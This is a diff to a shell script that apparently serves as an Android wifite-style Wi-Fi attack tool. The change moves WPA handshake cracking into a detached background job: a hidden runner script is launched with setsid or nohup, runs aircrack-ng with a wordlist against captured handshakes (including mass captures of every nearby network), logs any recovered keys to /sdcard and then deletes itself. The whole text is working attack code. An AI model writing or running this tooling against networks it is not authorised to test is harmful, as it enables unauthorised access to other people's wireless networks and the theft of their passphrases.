@@ -675,12 +675,37 @@ clients_of() {
     ' "$SCAN_CSV" 2>/dev/null | head -8 | tr "\n" " "
 }
 
-do_crack() {   # bssid capfile(chroot) wordlist(chroot)
-    echo "[*] Cracking with $(basename "$3")..."
-    case "$3" in
-        *.gz) run_chroot "zcat '$3' | aircrack-ng -w - -b $1 '$2' 2>/dev/null" ;;
-        *)    run_chroot "aircrack-ng -w '$3' -b $1 '$2' 2>/dev/null" ;;
-    esac | grep -iE "KEY FOUND|Passphrase not in"
+# Launch a DETACHED background crack on a saved cap. The crack only needs CPU +
+# the capture file (not the radio), so this lets the caller restore Wi-Fi
+# immediately instead of waiting out a dictionary run. Cracks a private copy so
+# a later capture can't clobber it; writes the result to a log on /sdcard.
+crack_bg() {   # bssid savedcap(android) wordlist(chroot) nicename
+    local bssid="$1" acap="$2" wl="$3" nm="$4" ts job log runner launcher
+    [ -f "$acap" ] || { echo "[i] crack skipped (no saved cap)"; return 1; }
+    ts=$(date +%Y%m%d-%H%M%S)
+    job="/root/.ckjob_${ts}.cap"
+    log="$SDCARD_CAP/crack_${nm}_${ts}.log"
+    cp "$acap" "$CHROOT$job" 2>/dev/null || return 1
+    case "$wl" in
+        *.gz) launcher="zcat '$wl' | aircrack-ng -w - -b $bssid '$job' 2>/dev/null" ;;
+        *)    launcher="aircrack-ng -w '$wl' -b $bssid '$job' 2>/dev/null" ;;
+    esac
+    runner="/data/local/tmp/.rm12crack_${ts}_$$.sh"
+    {
+        echo '#!/system/bin/sh'
+        echo "echo \"[crack] start \$(date)  net=$nm  bssid=$bssid  wordlist=$(basename "$wl")\" > '$log'"
+        echo "chroot $CHROOT /usr/bin/env -i PATH=/usr/sbin:/usr/bin:/sbin:/bin HOME=/root sh -c \"$launcher\" 2>/dev/null | grep -iE 'KEY FOUND|Passphrase not' >> '$log'"
+        echo "grep -qi 'KEY FOUND' '$log' || echo '[crack] key not in wordlist' >> '$log'"
+        echo "echo \"[crack] done \$(date)\" >> '$log'"
+        echo "rm -f '$CHROOT$job' '$runner'"
+    } > "$runner"
+    chmod 755 "$runner" 2>/dev/null
+    if command -v setsid >/dev/null 2>&1; then
+        setsid sh "$runner" >/dev/null 2>&1 </dev/null &
+    else
+        nohup sh "$runner" >/dev/null 2>&1 </dev/null &
+    fi
+    echo "[*] Cracking in background (Wi-Fi restores now). Result -> $log"
 }
 
 # --- Handshake validation (wifite model) ---------------------------------
@@ -774,7 +799,7 @@ capture_hs() {   # bssid channel essid [wordlist]
         echo "[OK] Saved -> $out"
         analyze_hs "$CHROOT_HS/hs-01.cap" "$bssid" "$essid"
         [ -z "$wl" ] && wl="$(default_wordlist)"
-        if [ -n "$wl" ]; then do_crack "$bssid" "$CHROOT_HS/hs-01.cap" "$wl"
+        if [ -n "$wl" ]; then crack_bg "$bssid" "$out" "$wl" "$nm"
         else echo "[i] No wordlist in chroot; crack later: aircrack-ng -w <list> -b $bssid '$out'"; fi
         return 0
     fi
@@ -821,13 +846,14 @@ capture_all() {   # [wordlist]
         if validate_hs "$CHROOT_HS/mass-01.cap" "$bssid" "$essid"; then
             echo "  [✓] ${essid:-<hidden>} ($bssid) — usable"
             if [ -n "$wl" ]; then
-                key=$(run_chroot "aircrack-ng -w '$wl' -b $bssid $CHROOT_HS/mass-01.cap 2>/dev/null" | grep -i "KEY FOUND" | sed -E 's/.*\[[ ]*(.*[^ ])[ ]*\].*/\1/')
-                [ -n "$key" ] && echo "       KEY FOUND: $key" || echo "       (not in wordlist)"
+                nm=$(echo "${essid:-net}" | tr -c 'A-Za-z0-9.-' '_' | tr -s '_' | sed 's/_*$//' | cut -c1-24)
+                crack_bg "$bssid" "$out" "$wl" "${nm}_$(echo "$bssid" | tr ':' '-')"
             fi
         fi
     done
     echo ""
     echo "[OK] Mass capture complete: $total usable, saved to $SDCARD_CAP/"
+    echo "[*] Any cracks are running in the background; Wi-Fi will be restored now."
 }
 
 # wifite-style target table (NUM / ESSID / CH / ENCR / PWR / CLIENTS), ranked by clients.
